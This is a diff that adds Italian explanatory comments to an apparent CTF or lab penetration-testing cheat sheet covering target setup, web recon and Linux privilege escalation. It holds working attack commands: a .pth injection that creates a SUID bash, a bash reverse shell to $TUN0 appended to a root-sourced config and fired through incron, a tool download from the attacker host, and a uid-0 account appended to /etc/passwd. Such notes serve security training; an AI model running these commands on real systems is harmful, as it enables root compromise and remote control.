@@ -70,14 +70,19 @@ Crea una directory di lavoro pulita per la macchina bersaglio con la struttura m
 ```bash
 # 1. Creazione struttura cartelle standard (solo scans, files, exploits)
 #> Workspace ordinato: output scansioni, file scaricati dal target, exploit da compilare
+#- mkdir -p : crea le cartelle (e le intermedie) senza errore se già esistono
+#- {scans,files,exploits} : espansione brace di bash — crea le tre cartelle in un colpo
 mkdir -p {scans,files,exploits}
 
 # 2. Aggiunta dell'IP e del dominio al file /etc/hosts
 #> Indispensabile per i vhost: molte web app rispondono solo al nome, non all'IP nudo
+#- echo "$IP $DOMAIN" : produce la riga host da aggiungere
+#- sudo tee -a /etc/hosts : accoda (-a) la riga al file di sistema con i privilegi di root
 echo "$IP $DOMAIN" | sudo tee -a /etc/hosts
 
 # 3. Test rapido di reachability ICMP
 #> Conferma che il target sia vivo e raggiungibile sulla VPN prima di perdere tempo a scansionare
+#- ping -c 2 : invia solo 2 pacchetti ICMP e termina (count 2)
 ping -c 2 $IP
 ```
 
@@ -364,6 +369,10 @@ openssl s_client -connect $IP:443 -servername $DOMAIN </dev/null 2>/dev/null | o
 
 # 4. Regex Scraping per Email, Sottodomini ed Endpoint API da bundle JS / HTML
 #> I bundle JS lato client contengono spesso endpoint API e indirizzi email non linkati altrove nel sito
+#- curl -s -k : scarica in silenzio il bundle ignorando il certificato TLS
+#- grep -oP : stampa solo (-o) le parti che combaciano usando regex Perl (-P)
+#- (?<=/api/) : lookbehind — cattura ciò che segue "/api/" senza includerlo
+#- sort -u : ordina ed elimina i duplicati
 curl -sk https://$DOMAIN/static/js/main.js | grep -oP '(?<=/api/)[a-zA-Z0-9_/.-]+' | sort -u
 curl -sk https://$DOMAIN/ | grep -oP '(?<=\\@)[a-zA-Z0-9.-]+\\.[a-zA-Z]{2,}' | sort -u
 ```
@@ -1161,14 +1170,18 @@ python3 -c 'import sys; print(sys.path)'
 
 # 2. Se una directory di moduli/plugin è scrivibile (es. /opt/tools/plugins/), inietta un file .pth:
 #> Un .pth con del codice Python viene eseguito al solo import: crea un bash SUID da innescare al prossimo avvio
+#- echo "import os; os.system(...)" > root.pth : scrive nel .pth il codice Python eseguito all'import
+#- cp /bin/bash ... && chmod +s : crea una copia di bash e le imposta il bit SUID
 echo "import os; os.system('cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash')" > /opt/tools/plugins/root.pth
 
 # 3. Esegui lo script autorizzato via sudo per innescare il payload:
 #> Lo script che sudo -l ti permette di lanciare come root importerà il modulo e attiverà il tuo .pth
+#- sudo /usr/bin/python3 <script> : esegue come root lo script consentito, che all'import attiva il tuo .pth
 sudo /usr/bin/python3 /opt/tools/app.py
 
 # 4. Ottieni la root shell:
 #> Il bash SUID creato dal payload ti dà una shell root con `-p` (mantiene i privilegi)
+#- /tmp/rootbash -p : lancia la bash SUID mantenendo i privilegi effettivi (-p) → shell root
 /tmp/rootbash -p
 ```
 
@@ -1184,15 +1197,18 @@ Ispeziona le regole del filesystem monitorate da `incron`:
 ```bash
 # 1. Controlla regole attive di incron
 #> incron è un cron ma basato su eventi filesystem: meno noto di crontab, spesso non viene controllato dagli admin
+#- cat /etc/incron.d/* : legge tutte le regole incron; 2>/dev/null scarta l'errore se la cartella non esiste
 cat /etc/incron.d/* 2>/dev/null
 
 # 2. Se vedi una regola che monitora una cartella (es. su IN_CLOSE_WRITE esegue uno script root):
 #> Se lo script root triggerato include (source) un file scrivibile, ci inietti la reverse shell
 # E lo script root fa il 'source' (. /etc/...) di un file scrivibile, inietta il payload in quel file:
+#- echo '...' >> file.conf : accoda (>>) la reverse shell al file incluso dallo script root
 echo 'bash -i >& /dev/tcp/'$TUN0'/'$LPORT' 0>&1 &' >> /etc/percorso/file_incluso.conf
 
 # 3. Triggera l'evento scrivendo nella cartella monitorata:
 #> Scrivendo nella cartella monitorata fai scattare incron, che esegue lo script root con il tuo payload incluso
+#- touch <file> : crea/aggiorna un file nella cartella monitorata, innescando l'evento incron (es. IN_CLOSE_WRITE)
 touch /var/spool/cartella_monitorata/trigger_file
 ```
 
@@ -1203,6 +1219,8 @@ touch /var/spool/cartella_monitorata/trigger_file
 ```bash
 # Ispeziona i crontab standard e timer di sistema
 #> Un job root che esegue uno script scrivibile o con path debole è privesc garantita: controlla sempre qui
+#- cat /etc/crontab /etc/cron.*/* : legge il crontab di sistema e i job nelle cartelle cron.*
+#- systemctl list-timers : elenca i timer systemd (il cron moderno)
 cat /etc/crontab /etc/cron.*/* 2>/dev/null
 systemctl list-timers 2>/dev/null
 ```
@@ -1231,6 +1249,8 @@ curl -s http://$TUN0/pspy64 -o /dev/shm/pspy64 && chmod +x /dev/shm/pspy64
 ```bash
 # Identifica porte locali e relativi servizi systemd associati (bypassando il mascheramento dei processi per non-root)
 #> Porte solo-localhost sono servizi interni non esposti: mappa chi ascolta cosa prima di cercare privesc specifiche
+#- ss -t -u -l : socket TCP e UDP solo in ascolto; -p processo, -n numerico, -e info estese
+#- awk / column -t : riformatta l'output in colonne allineate (protocollo, indirizzo, servizio)
 ss -tulpne | awk 'NR>1 {print $1, $5, $(NF-1)}' | column -t
 ```
 
@@ -1270,6 +1290,7 @@ echo "root2:${PASS_HASH}:0:0:root:/root:/bin/bash" >> /etc/passwd
 
 # Passa direttamente all'account root creato
 #> Accedi con la password che hai scelto: root completo senza craccare nulla
+#- su - root2 : diventa l'utente root2 appena creato (il trattino carica l'ambiente di login completo)
 su - root2
 ```
 
